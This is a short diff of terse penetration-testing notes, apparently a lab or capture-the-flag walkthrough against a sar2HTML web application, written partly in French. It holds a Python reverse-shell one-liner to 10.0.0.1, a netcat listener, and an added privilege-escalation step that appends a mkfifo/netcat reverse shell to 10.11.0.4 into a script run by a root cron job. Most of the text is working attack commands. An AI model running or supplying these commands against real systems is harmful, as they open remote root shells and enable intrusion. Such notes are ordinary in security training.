@@ -31,6 +31,13 @@ http://192.168.182.35/sar2HTML
 https://www.exploit-db.com/exploits/49344
 python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4242));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'
 nc -lvnp 4444
+Elevation de Privilège
+cron tab
+Excécution d'un cron tab avec root
+Write.sh
+echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.11.0.4 1234 >/tmp/f" >> write.sh
+
+
 
 
 
